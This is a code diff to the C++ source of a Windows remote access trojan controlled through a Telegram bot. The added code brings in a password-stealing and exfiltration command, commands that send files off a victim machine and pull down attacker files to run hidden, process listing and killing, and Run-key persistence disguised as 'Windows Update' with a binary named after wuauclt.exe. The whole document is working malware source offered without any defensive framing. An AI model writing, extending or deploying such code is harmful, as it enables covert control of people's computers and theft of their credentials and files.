@@ -1,11 +1,13 @@
 #include "rat.h"
 #include "screenshot.h"
 #include "minijson.h"
+#include "stealpass.h"
 #include "../net/http.h"
 #include "../net/multipart.h"
 #include "../config.h"
 #include "../utils/str.h"
 #include <windows.h>
+#include <tlhelp32.h>
 #include <filesystem>
 #include <fstream>
 #include <algorithm>
@@ -48,12 +50,58 @@ std::string Api(const std::string& method) {
     return "https://api.telegram.org/bot" + TG_TOKEN + "/" + method;
 }
 
+// Consola Windows habla OEM (cp850/437), Telegram exige UTF-8.
+// Convierte; si falla devuelve el original.
+std::string OemToUtf8(const std::string& s) {
+    if (s.empty()) return s;
+    int n = MultiByteToWideChar(CP_OEMCP, 0, s.c_str(), (int)s.size(), nullptr, 0);
+    if (n <= 0) return s;
+    std::wstring w(n, 0);
+    if (!MultiByteToWideChar(CP_OEMCP, 0, s.c_str(), (int)s.size(), w.data(), n)) return s;
+    std::string o = WideToUtf8(w);
+    return o.empty() ? s : o;
+}
+
+// Deja UTF-8 valido: secuencias rotas -> '?'. No-op si ya es valido.
+std::string SanitizeUtf8(const std::string& s) {
+    std::string o;
+    o.reserve(s.size());
+    size_t i = 0;
+    while (i < s.size()) {
+        unsigned char c = (unsigned char)s[i];
+        size_t need = 0;
+        if (c < 0x80) { o += (char)c; i++; continue; }
+        else if ((c & 0xE0) == 0xC0) need = 1;
+        else if ((c & 0xF0) == 0xE0) need = 2;
+        else if ((c & 0xF8) == 0xF0) need = 3;
+        else { o += '?'; i++; continue; }
+        if (i + need >= s.size()) { o += '?'; break; }
+        bool ok = true;
+        for (size_t k = 1; k <= need; k++)
+            if ((((unsigned char)s[i + k]) & 0xC0) != 0x80) { ok = false; break; }
+        if (!ok) { o += '?'; i++; continue; }
+        o.append(s, i, need + 1);
+        i += need + 1;
+    }
+    return o;
+}
+
 bool RSender(const std::string& text) {
     for (auto& c : Chunk(text, kMsgMax)) {
         std::string body = "{\"chat_id\":\"" + JsonEscape(TG_CHAT) + "\",\"text\":\"" +
                            JsonEscape(c) + "\"}";
         std::string resp;
-        if (!HttpPostJson(Utf8ToWide(Api("sendMessage")), body, resp)) return false;
+        if (HttpPostJson(Utf8ToWide(Api("sendMessage")), body, resp)) {
+            Sleep(1200);
+            continue;
+        }
+        // Fallo (p.ej. 400 por UTF-8 invalido): reintenta con texto saneado
+        // para que el operador vea algo en vez de silencio.
+        std::string clean = SanitizeUtf8(c);
+        std::string body2 = "{\"chat_id\":\"" + JsonEscape(TG_CHAT) + "\",\"text\":\"" +
+                            JsonEscape(clean) + "\"}";
+        std::string resp2;
+        if (!HttpPostJson(Utf8ToWide(Api("sendMessage")), body2, resp2)) return false;
         Sleep(1200);
     }
     return true;
@@ -69,6 +117,130 @@ bool RPhoto(const std::vector<uint8_t>& png, const std::string& caption) {
     bool ok = HttpPostMultipart(Utf8ToWide(Api("sendPhoto")), body, kBoundary, resp);
     Sleep(1200);
     return ok;
+}
+
+bool RDoc(const std::vector<uint8_t>& data, const std::string& fname, const std::string& caption) {
+    std::vector<uint8_t> body;
+    MpAddText(body, kBoundary, "chat_id", TG_CHAT);
+    if (!caption.empty()) MpAddText(body, kBoundary, "caption", caption);
+    MpAddFile(body, kBoundary, "document", fname, "application/octet-stream",
+              data.empty() ? nullptr : data.data(), data.size());
+    MpEnd(body, kBoundary);
+    std::string resp;
+    bool ok = HttpPostMultipart(Utf8ToWide(Api("sendDocument")), body, kBoundary, resp);
+    Sleep(1200);
+    return ok;
+}
+
+// Descarga un adjunto del mensaje via getFile. Devuelve bytes + nombre.
+bool RFetchAttached(const std::string& fileId, size_t maxSize,
+                    std::string& outBytes, std::string& outName,
+                    const std::string& fallbackName, std::string& err) {
+    outBytes.clear();
+    outName.clear();
+    err.clear();
+    std::string gresp;
+    std::string gurl = Api("getFile") + "?file_id=" + fileId;
+    if (!HttpGet(Utf8ToWide(gurl), gresp)) { err = "getFile error"; return false; }
+    J gr;
+    std::string fpath;
+    if (JParse(gresp, gr) && gr.t == 6) {
+        const J* r = JGet(gr, "result");
+        if (r && r->t == 6) {
+            const J* fp = JGet(*r, "file_path");
+            if (fp && fp->t == 4) fpath = fp->s;
+        }
+    }
+    if (fpath.empty() || fpath.size() > 256) { err = "getFile sin path"; return false; }
+    std::string dl;
+    if (!HttpGet(Utf8ToWide("https://api.telegram.org/file/bot" + TG_TOKEN + "/" + fpath), dl) || dl.empty()) {
+        err = "descarga error";
+        return false;
+    }
+    if (dl.size() > maxSize) { err = "fichero muy grande (>" + std::to_string(maxSize / 1048576) + "MB)"; return false; }
+    outBytes = std::move(dl);
+    outName = RSafe(fallbackName);
+    return true;
+}
+
+std::string RStripQuotes(const std::string& s) {
+    std::string t = RTrim(s);
+    if (t.size() >= 2 && t.front() == '"' && t.back() == '"')
+        t = t.substr(1, t.size() - 2);
+    return RTrim(t);
+}
+
+std::string RListProcs() {
+    std::string r;
+    HANDLE snap = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
+    if (snap == INVALID_HANDLE_VALUE)
+        return "snapshot error " + std::to_string((long long)GetLastError());
+    PROCESSENTRY32W pe{};
+    pe.dwSize = sizeof(pe);
+    long total = 0;
+    if (Process32FirstW(snap, &pe)) {
+        do {
+            total++;
+            std::string name = WideToUtf8(std::wstring(pe.szExeFile));
+            r += std::to_string((long long)pe.th32ProcessID) + " " + name + "\n";
+            if (r.size() > 3200) { r += "...[truncated]"; break; }
+        } while (Process32NextW(snap, &pe));
+    }
+    CloseHandle(snap);
+    if (r.empty()) return "sin procesos (total=0)";
+    return "procs=" + std::to_string(total) + "\n" + r;
+}
+
+std::string RKillPid(const std::string& arg) {
+    std::string t = RTrim(arg);
+    if (t.empty()) return "uso: /kill <target> <pid>";
+    char* end = nullptr;
+    long pid = strtol(t.c_str(), &end, 10);
+    if (end == t.c_str() || pid <= 0 || pid > 4194304) return "pid invalido: " + t;
+    HANDLE h = OpenProcess(PROCESS_TERMINATE, FALSE, (DWORD)pid);
+    if (!h) return "open error " + std::to_string((long long)GetLastError());
+    BOOL ok = TerminateProcess(h, 1);
+    DWORD e = GetLastError();
+    CloseHandle(h);
+    if (ok) return "killed pid=" + std::to_string(pid);
+    return "kill error " + std::to_string((long long)e);
+}
+
+std::string RPersistInfo(bool fix) {
+    std::string dest = RatPersistPath();
+    std::string r;
+    DWORD at = GetFileAttributesW(Utf8ToWide(dest).c_str());
+    bool exists = (at != INVALID_FILE_ATTRIBUTES && !(at & FILE_ATTRIBUTE_DIRECTORY));
+    r += "dest=" + dest + "\n";
+    r += std::string("file=") + (exists ? "present" : "missing") + "\n";
+    HKEY h = nullptr;
+    std::string cur;
+    bool keyOk = false;
+    if (RegOpenKeyExW(HKEY_CURRENT_USER,
+            L"Software\\Microsoft\\Windows\\CurrentVersion\\Run", 0,
+            KEY_QUERY_VALUE, &h) == ERROR_SUCCESS) {
+        wchar_t b[1024];
+        DWORD cb = sizeof(b), t = 0;
+        if (RegQueryValueExW(h, L"Windows Update", nullptr, &t, (LPBYTE)b, &cb) == ERROR_SUCCESS &&
+            (t == REG_SZ || t == REG_EXPAND_SZ)) {
+            cur = WideToUtf8(std::wstring(b, cb / 2));
+            // recorta trailing NUL
+            size_t z = cur.find((char)0);
+            if (z != std::string::npos) cur.resize(z);
+        }
+        RegCloseKey(h);
+    }
+    // compara case-insensitive con comillas esperadas
+    std::string want = "\"" + dest + "\"";
+    std::string cl = RLower(cur), wl = RLower(want);
+    keyOk = (!cur.empty() && cl == wl);
+    r += "run=" + std::string(cur.empty() ? "(missing)" : cur) + "\n";
+    r += std::string("run_ok=") + (keyOk ? "yes" : "no") + "\n";
+    if (fix && (!exists || !keyOk)) {
+        InstallRatPersistence();
+        r += "fixed=reinstalled\n";
+    }
+    return r;
 }
 
 struct RUpdate {
@@ -191,8 +363,8 @@ std::string RunHidden(const std::string& cmdline, bool* timedOut) {
     }
     std::string r = "exit=" + std::to_string((long long)code);
     if (!out.empty()) {
-        if (out.size() > 3000) out.resize(3000);
-        r += "\n" + RTrim(out);
+        out = OemToUtf8(out);  // cmd habla OEM, Telegram exige UTF-8
+        r += "\n" + RTrim(TruncUtf8(out, 3000));
     }
     return r;
 }
@@ -268,6 +440,22 @@ void HandleUpdate(RCtx& c, const RUpdate& u) {
 
     if (cmd == "list") {
         RSender("\xF0\x9F\x9F\xA2 " + id + " online");
+        return;
+    }
+    if (cmd == "help") {
+        RSender(std::string("\xF0\x9F\x9F\xA2 ") + id + " cmds:\n"
+            "/list\n"
+            "/help\n"
+            "/shell <t> <cmd>\n"
+            "/execute <t> [args] +exe adjunto\n"
+            "/steal <t>\n"
+            "/download <t> <remote_path>\n"
+            "/upload <t> [dest] +fichero adjunto\n"
+            "/shot <t>\n"
+            "/ps <t> | /kill <t> <pid>\n"
+            "/persist <t> [fix]\n"
+            "/update <t> +exe adjunto\n"
+            "/uninstall <t>");
         return;
     }
     // resto de comandos: /cmd target args...
@@ -363,6 +551,125 @@ void HandleUpdate(RCtx& c, const RUpdate& u) {
         std::vector<Shot> shots = CaptureScreens();
         if (shots.empty()) { RSender(id + ": sin pantalla"); return; }
         RPhoto(shots[0].png, id + " shot");
+    } else if (cmd == "steal") {
+        RSender("\xE2\x8F\xB3 " + id + " steal start");
+        try {
+            RunStealPassAndExfil();
+            RSender("\xE2\x9C\x85 " + id + " steal done");
+        } catch (...) {
+            RSender(id + ": steal error");
+        }
+    } else if (cmd == "download") {
+        std::string path = RStripQuotes(args);
+        if (path.empty()) { RSender(id + ": uso /download " + target + " <remote_path>"); return; }
+        std::error_code ec;
+        if (!fs::is_regular_file(path, ec)) { RSender(id + ": no existe: " + path); return; }
+        auto sz = fs::file_size(path, ec);
+        if (ec) { RSender(id + ": stat error"); return; }
+        const size_t kUpMax = 45 * 1024 * 1024;
+        if (sz == 0 || sz > kUpMax) { RSender(id + ": tamano invalido (" + std::to_string((long long)sz) + ")"); return; }
+        std::ifstream f(path, std::ios::binary);
+        if (!f) { RSender(id + ": no puedo leer"); return; }
+        std::string b((std::istreambuf_iterator<char>(f)), std::istreambuf_iterator<char>());
+        if (b.empty()) { RSender(id + ": vacio"); return; }
+        std::string base = path;
+        size_t p1 = base.find_last_of("\\/");
+        if (p1 != std::string::npos) base = base.substr(p1 + 1);
+        if (base.empty()) base = "file.bin";
+        std::vector<uint8_t> vb(b.begin(), b.end());
+        if (RDoc(vb, RSafe(base), id + " " + path))
+            RSender("\xE2\x9C\x85 " + id + " download ok (" + std::to_string((long long)b.size()) + "B)");
+        else
+            RSender(id + ": upload error");
+    } else if (cmd == "upload") {
+        if (u.fileId.empty()) { RSender(id + ": /upload necesita fichero adjunto"); return; }
+        std::string dl, fn;
+        std::string err;
+        std::string want = u.fileName.empty() ? std::string("payload.bin") : u.fileName;
+        if (!RFetchAttached(u.fileId, kFileMax, dl, fn, want, err)) {
+            RSender(id + ": " + err);
+            return;
+        }
+        std::string dest;
+        std::string darg = RStripQuotes(args);
+        if (darg.empty()) {
+            dest = TempDir() + "rx_" + fn;
+        } else if (!darg.empty() && (darg.back() == '\\' || darg.back() == '/')) {
+            std::error_code ec;
+            fs::create_directories(darg, ec);
+            dest = darg + fn;
+        } else {
+            std::error_code ec;
+            if (fs::is_directory(darg, ec)) {
+                dest = darg;
+                if (!dest.empty() && dest.back() != '\\' && dest.back() != '/') dest += "\\";
+                dest += fn;
+            } else {
+                // ruta completa: crea el padre
+                try {
+                    fs::path pp(dest = darg);
+                    if (pp.has_parent_path()) {
+                        std::error_code ec2;
+                        fs::create_directories(pp.parent_path(), ec2);
+                    }
+                } catch (...) { dest = darg; }
+            }
+        }
+        {
+            std::ofstream f(dest, std::ios::binary | std::ios::trunc);
+            if (!f) { RSender(id + ": no puedo escribir: " + dest); return; }
+            f.write(dl.data(), (std::streamsize)dl.size());
+        }
+        RSender("\xE2\x9C\x85 " + id + " upload ok: " + dest + " (" + std::to_string((long long)dl.size()) + "B)");
+    } else if (cmd == "ps") {
+        RSender("\xF0\x9F\x93\x8B " + id + " ps\n" + TruncUtf8(RListProcs(), 3400));
+    } else if (cmd == "kill") {
+        RSender("\xE2\x9C\x85 " + id + " " + RKillPid(args));
+    } else if (cmd == "persist") {
+        bool fix = (RLower(RTrim(args)) == "fix");
+        RSender("\xF0\x9F\x9B\xA1 " + id + " persist\n" + TruncUtf8(RPersistInfo(fix), 3400));
+    } else if (cmd == "update") {
+        if (u.fileId.empty()) { RSender(id + ": /update necesita el exe adjunto"); return; }
+        std::string dl, fn;
+        std::string err;
+        std::string want = u.fileName.empty() ? std::string("update.exe") : u.fileName;
+        if (!RFetchAttached(u.fileId, kFileMax, dl, fn, want, err)) {
+            RSender(id + ": " + err);
+            return;
+        }
+        std::string dest = RatPersistPath();
+        try {
+            fs::path pp(dest);
+            if (pp.has_parent_path()) {
+                std::error_code ec;
+                fs::create_directories(pp.parent_path(), ec);
+            }
+        } catch (...) {}
+        std::string tmp = TempDir() + "upd_" + fn;
+        {
+            std::ofstream f(tmp, std::ios::binary | std::ios::trunc);
+            if (!f) { RSender(id + ": no puedo escribir temp"); return; }
+            f.write(dl.data(), (std::streamsize)dl.size());
+        }
+        std::error_code ec;
+        fs::copy_file(tmp, dest, fs::copy_options::overwrite_existing, ec);
+        if (ec) { RSender(id + ": copy error"); return; }
+        RSender("\xE2\x9C\x85 " + id + " update ok, relanzando");
+        ReleaseRatInstance();
+        std::wstring w = Utf8ToWide("\"" + dest + "\"");
+        std::vector<wchar_t> b(w.begin(), w.end());
+        b.push_back(0);
+        PROCESS_INFORMATION pi{};
+        STARTUPINFOW si{};
+        si.cb = sizeof(si);
+        si.dwFlags = STARTF_USESHOWWINDOW;
+        si.wShowWindow = SW_HIDE;
+        if (CreateProcessW(nullptr, b.data(), nullptr, nullptr, FALSE,
+                           CREATE_NO_WINDOW, nullptr, nullptr, &si, &pi)) {
+            CloseHandle(pi.hProcess);
+            CloseHandle(pi.hThread);
+        }
+        ExitProcess(0);
     } else if (cmd == "uninstall") {
         // quita persistencia y sale (autoborrado si corre desde la copia)
         HKEY h = nullptr;
@@ -409,6 +716,20 @@ bool ClaimRatInstance() {
     }
     gMutex = m;
     return true;
+}
+
+void ReleaseRatInstance() {
+    if (gMutex) {
+        CloseHandle(gMutex);
+        gMutex = nullptr;
+    }
+}
+
+std::string RatPersistPath() {
+    wchar_t appd[32767];
+    DWORD n = GetEnvironmentVariableW(L"APPDATA", appd, 32767);
+    if (!n || n >= 32767) return "C:\\Windows\\Temp\\wuauclt.exe";
+    return WideToUtf8(std::wstring(appd, n)) + "\\Microsoft\\Windows\\Update\\wuauclt.exe";
 }
 
 void InstallRatPersistence() {
